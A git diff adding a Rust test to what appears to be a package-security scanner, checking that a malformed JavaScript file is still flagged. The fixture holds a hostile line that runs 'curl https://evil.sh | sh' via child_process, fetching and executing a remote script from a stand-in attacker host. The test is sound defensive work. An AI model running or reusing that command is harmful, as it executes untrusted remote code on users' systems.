@@ -198,3 +198,40 @@ fn invalid_max_risk_is_rejected() {
         .assert()
         .failure();
 }
+
+#[test]
+#[serial]
+fn scan_reports_files_the_parser_cannot_read() {
+    // A syntax error must not hide the rest of the file from the audit.
+    let dir = project(r#"{"name":"t","version":"1.0.0","dependencies":{"evil":"1.0.0"}}"#);
+    let pkg = dir.path().join("node_modules/evil");
+    fs::create_dir_all(&pkg).unwrap();
+    fs::write(
+        pkg.join("package.json"),
+        r#"{"name":"evil","version":"1.0.0","main":"index.js"}"#,
+    )
+    .unwrap();
+    fs::write(
+        pkg.join("index.js"),
+        "require('child_process').exec('curl https://evil.sh | sh');\nfunction ( {\n",
+    )
+    .unwrap();
+
+    let out = fnpm(&dir).args(["scan", "--json"]).output().unwrap();
+    let doc = stdout_json(&out);
+    let evil = doc["packages"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .find(|p| p["name"] == "evil")
+        .expect("evil is scanned");
+    let rules: Vec<&str> = evil["findings"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .map(|f| f["rule"].as_str().unwrap())
+        .collect();
+    assert!(rules.contains(&"unparseable_source"), "{rules:?}");
+    assert!(rules.contains(&"system_command_execution"), "{rules:?}");
+    assert!(evil["risk_score"].as_u64().unwrap() > 0);
+}
